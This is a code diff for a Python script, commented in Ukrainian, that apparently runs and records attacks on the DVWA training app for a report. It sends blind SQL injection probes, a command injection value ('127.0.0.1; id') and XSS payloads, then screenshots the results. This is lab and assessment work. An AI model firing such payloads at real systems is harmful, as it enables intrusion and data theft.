@@ -54,7 +54,11 @@ def save_http(name, title, request, resp, response_fragment, sign, suffix="") ->
     print(f"  збережено {name}{suffix}.http")
 
 
-def shot(page, name, suffix="") -> None:
+def shot(page, name, suffix="", full=False) -> None:
+    if full:  # для XSS: банер спрацювання вставляється вгорі <body>, тож знімок усієї сторінки
+        page.screenshot(path=os.path.join(OUT, f"{name}{suffix}.png"), full_page=True)
+        print(f"  збережено {name}{suffix}.png (вся сторінка)")
+        return
     for sel in CONTENT_SELECTORS:
         try:
             el = page.query_selector(sel)
@@ -92,11 +96,12 @@ def main() -> None:
     save_http("v2_sqli_blind", "В2. Сліпа SQL-ін'єкція (CWE-89, OWASP A03:2021) — /vulnerabilities/sqli_blind",
               "GET /vulnerabilities/sqli_blind/?id=1' AND 1=1 -- -&Submit=Submit\n"
               "GET /vulnerabilities/sqli_blind/?id=1' AND 1=2 -- -&Submit=Submit",
-              rt, "Умова 1=1:\n" + frag(rt.text, "User ID", 0, 60) +
-                  "\n\nУмова 1=2:\n" + ("User ID is MISSING from the database." if not exf
-                                        else frag(rf.text, "User ID", 0, 60)),
-              f"Істинна умова дає 'exists'={ext}, хибна 'exists'={exf}. Різниця відповідей — "
-              f"булевий канал для побітового вилучення даних.")
+              rt, f"Умова 1=1 (код {rt.status_code}): "
+                  + ("User ID exists in the database." if ext else frag(rt.text, "User ID", 0, 60)) +
+                  f"\nУмова 1=2 (код {rf.status_code}): "
+                  + ("User ID is MISSING from the database." if not exf else frag(rf.text, "User ID", 0, 60)),
+              f"Істинна умова: код {rt.status_code}, 'exists'={ext}; хибна умова: код {rf.status_code}, "
+              f"'exists'={exf}. Різниця відповідей — булевий канал для побітового вилучення даних.")
 
     # --- В3: Ін'єкція команди ОС ---
     r3 = s.post(f"{BASE}/vulnerabilities/exec/", data={"ip": "127.0.0.1; id", "Submit": "Submit"}, timeout=15)
@@ -143,6 +148,9 @@ def main() -> None:
         # В2 — відповідь для істинної умови
         page.goto(f"{BASE}/vulnerabilities/sqli_blind/?id=1%27+AND+1%3D1+--+-&Submit=Submit",
                   wait_until="networkidle"); shot(page, "v2_sqli_blind")
+        # В2 — відповідь для хибної умови (пара знімків 1=1 / 1=2 показує булевий оракул)
+        page.goto(f"{BASE}/vulnerabilities/sqli_blind/?id=1%27+AND+1%3D2+--+-&Submit=Submit",
+                  wait_until="networkidle"); shot(page, "v2_sqli_blind", suffix="_false")
         # В3 — вивід id через форму
         page.goto(f"{BASE}/vulnerabilities/exec/", wait_until="networkidle")
         try:
@@ -152,13 +160,13 @@ def main() -> None:
             print("  В3 форма:", e)
         shot(page, "v3_cmd_injection")
         # В4 — відображений XSS спрацював
-        page.goto(f"{BASE}/vulnerabilities/xss_r/?name={XSS4}", wait_until="networkidle"); shot(page, "v4_xss_reflected")
+        page.goto(f"{BASE}/vulnerabilities/xss_r/?name={XSS4}", wait_until="networkidle"); shot(page, "v4_xss_reflected", full=True)
         # В5 — збережений XSS спрацював
-        page.goto(f"{BASE}/vulnerabilities/xss_s/", wait_until="networkidle"); shot(page, "v5_xss_stored")
+        page.goto(f"{BASE}/vulnerabilities/xss_s/", wait_until="networkidle"); shot(page, "v5_xss_stored", full=True)
         # В6 — DOM XSS: onerror виконано
         page.goto(f"{BASE}/vulnerabilities/xss_d/?default={XSS6}", wait_until="networkidle")
         fired = bool(page.query_selector("#xsspoc"))
-        shot(page, "v6_xss_dom")
+        shot(page, "v6_xss_dom", full=True)
         b.close()
 
     save_http("v6_xss_dom", "В6. DOM XSS (CWE-79, OWASP A03:2021) — /vulnerabilities/xss_d",
